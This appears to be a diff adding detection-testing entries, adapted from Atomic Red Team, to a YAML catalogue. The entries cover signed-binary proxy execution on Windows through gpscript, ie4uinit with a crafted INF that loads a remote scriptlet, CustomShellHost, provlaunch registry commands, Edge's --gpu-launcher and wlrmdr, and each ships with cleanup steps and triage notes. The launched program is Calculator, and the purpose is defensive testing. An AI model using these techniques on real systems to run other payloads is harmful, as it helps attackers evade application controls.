+    name: Group Policy logon scripts run with gpscript /logon
+    description: Runs gpscript /logon, which runs the logon scripts set in Group Policy for the user. Attackers who
+      can change those scripts use it to run them on demand.
+    source:
+      type: art
+      art_guid: 5bcda9cd-8e85-48fa-861d-b5a85d91d48c
+      art_name: Lolbin Gpscript logon option
+      changes: The exit code is the success check; it only runs scripts already configured, so nothing is cleaned
+        up.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: cmd
+      command: |
+        Gpscript /logon || exit /b 1
+    success_criteria: gpscript runs and exits 0.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. gpscript.exe started by anything other than the logon process.
+      false_positives: Users refreshing Group Policy.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 5358af35-55ec-4eb6-9167-38e915eb3909
+    name: Group Policy startup scripts run with gpscript /startup
+    description: Runs gpscript /startup, which runs the computer startup scripts set in Group Policy.
+    source:
+      type: art
+      art_guid: f8da74bb-21b8-4af9-8d84-f2c8e4a220e3
+      art_name: Lolbin Gpscript startup option
+      changes: The exit code is the success check; it only runs scripts already configured, so nothing is cleaned
+        up.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: cmd
+      command: |
+        Gpscript /startup || exit /b 1
+    success_criteria: gpscript runs and exits 0.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. gpscript.exe started outside boot.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 270dd417-8d9d-484e-b4a6-2e2f33b6cab2
+    name: Remote scriptlet run through a copied ie4uinit.exe and INF
+    description: Copies ie4uinit.exe to a temp folder next to a crafted ieuinit.inf and runs it with -BaseSettings;
+      ie4uinit reads the INF beside it, which runs a remote scriptlet that starts Calculator.
+    source:
+      type: art
+      art_guid: 13c0804e-615e-43ad-b223-2dfbacd0b0b3
+      art_name: Lolbas ie4uinit.exe use as proxy
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; ART's INF is written inline with the scriptlet URL pinned to a fixed ART commit; cleanup
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      Path_ie4uinit:
+        description: Path to ie4uinit.exe.
+        type: path
+        default: C:\Windows\System32\ie4uinit.exe
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218" | Out-Null
+        Copy-Item "#{Path_ie4uinit}" "$env:TEMP\simtest-T1218\ie4uinit.exe" -Force
+        @'
+        [version]
+        signature="$CHICAGO$"
+        AdvancedINF=2.0
+
+        [DefaultInstall.Windows7]
+        UnRegisterOCXs=FunRun
+
+        [FunRun]
+        %11%\scrobj.dll,NI,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218/src/test.sct
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218\ieuinit.inf" -Encoding ASCII
+        & "$env:TEMP\simtest-T1218\ie4uinit.exe" -BaseSettings
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Remove-Item "$env:TEMP\simtest-T1218" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1218") { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. ie4uinit.exe running outside System32.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: e9dbed36-2bba-49d3-915c-b28776c59876
+    name: Program started with CustomShellHost.exe as a fake explorer.exe
+    description: Copies CustomShellHost.exe and a renamed Calculator (as explorer.exe) into one folder and runs CustomShellHost,
+      which starts the explorer.exe next to it.
+    source:
+      type: art
+      art_guid: b1eeb683-90bb-4365-bbc2-2689015782fe
+      art_name: LOLBAS CustomShellHost to Spawn Process
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; the folder is C:\SimTestCSH (ART uses C:\test, which may hold real files and is deleted
+        in its cleanup); skipped where CustomShellHost.exe is missing; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      dest_path:
+        description: Folder to create.
+        type: path
+        default: C:\SimTestCSH
+    dependencies:
+      - check: if (Test-Path "C:\Windows\System32\CustomShellHost.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: CustomShellHost.exe exists (Windows 11)
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        $d = "#{dest_path}"
+        New-Item -Path $d -ItemType Directory -Force | Out-Null
+        Copy-Item -Path "C:\Windows\System32\CustomShellHost.exe" -Destination "$d\customshellhost.exe" -Force
+        Copy-Item -Path "C:\Windows\System32\calc.exe" -Destination "$d\explorer.exe" -Force
+        Start-Process "$d\customshellhost.exe"
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc, explorer -ErrorAction SilentlyContinue | Where-Object { $_.Path -like "#{dest_path}*" -or $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: CustomShellHost starts the fake explorer.exe.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Get-Process explorer, customshellhost -ErrorAction SilentlyContinue | Where-Object { $_.Path -like "#{dest_path}*" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 1
+        Remove-Item -Path "#{dest_path}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        if (Test-Path "#{dest_path}") { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. explorer.exe running from anywhere but C:\Windows.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 761b7074-93f2-44a2-934d-5c8ef34cfac3
+    name: Command run by provlaunch.exe from a provisioning registry key
+    description: Writes a provisioning command under HKLM\SOFTWARE\Microsoft\Provisioning\Commands and runs provlaunch.exe,
+      which runs that command (Calculator).
+    source:
+      type: art
+      art_guid: ab76e34f-28bf-441f-a39c-8db4835b89cc
+      art_name: Provlaunch.exe Executes Arbitrary Command via Registry Key
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; the runner records and restores the registry values and removes the keys it created
+        (ART leaves them behind); /f is added so reg.exe does not prompt; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "C:\Windows\System32\provlaunch.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: provlaunch.exe exists
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Provisioning\Commands\LOLBin\dummy1
+        value: altitude
+      - key: HKLM\SOFTWARE\Microsoft\Provisioning\Commands\LOLBin\dummy1\dummy2
+        value: Commandline
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        reg.exe add HKLM\SOFTWARE\Microsoft\Provisioning\Commands\LOLBin\dummy1 /v altitude /t REG_DWORD /d 0 /f | Out-Null
+        reg.exe add HKLM\SOFTWARE\Microsoft\Provisioning\Commands\LOLBin\dummy1\dummy2 /v Commandline /d calc.exe /f | Out-Null
+        c:\windows\system32\provlaunch.exe LOLBin
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. Registry writes under Provisioning\Commands; provlaunch.exe child processes.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 96452a0e-a401-4f18-95b2-0e3901fbc0e2
+    name: Program started through Edge's --gpu-launcher option
+    description: Starts Edge with --gpu-launcher pointing at Calculator, so msedge.exe launches it as its GPU process.
+    source:
+      type: art
+      art_guid: e5eedaed-ad42-4c1e-8783-19529738a349
+      art_name: LOLBAS Msedge to Spawn Process
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; Edge processes running before are recorded too, and only new ones are closed (ART kills
+        every Edge and Calculator on the machine); cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Test-Path "C:\Program Files\Microsoft\Edge\Application\msedge.exe") -or (Test-Path "C:\Program
+          Files (x86)\Microsoft\Edge\Application\msedge.exe")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Edge is installed
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        @(Get-Process msedge -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-edge-before.txt"
+        $edgePath = @("C:\Program Files\Microsoft\Edge\Application\msedge.exe", "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe") | Where-Object { Test-Path $_ } | Select-Object -First 1
+        if (-not $edgePath) { Write-Error "Edge not found"; exit 1 }
+        & $edgePath --disable-gpu-sandbox --gpu-launcher="C:\Windows\System32\calc.exe &&"
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts from Edge.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        if (Test-Path "$env:TEMP\simtest-edge-before.txt") { $eb = @(Get-Content "$env:TEMP\simtest-edge-before.txt"); Get-Process msedge -ErrorAction SilentlyContinue | Where-Object { $eb -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue; Remove-Item "$env:TEMP\simtest-edge-before.txt" -Force }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. msedge.exe with --gpu-launcher or --renderer-cmd-prefix arguments.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: a0ee6366-e405-45e5-a12f-4b68755f3c7a
+    name: Program started with wlrmdr.exe
+    description: Uses wlrmdr.exe, the Windows logon reminder, to start a program through its -u option.
+    source:
+      type: art
+      art_guid: 7816c252-b728-4ea6-a683-bd9441ca0b71
+      art_name: System Binary Proxy Execution - Wlrmdr Lolbin
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      payload_path:
+        description: Program to start.
+        type: path
+        default: C:\Windows\System32\calc.exe
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        wlrmdr.exe -s 3600 -f 0 -t _ -m _ -a 11 -u "#{payload_path}"
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. wlrmdr.exe with -u arguments.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
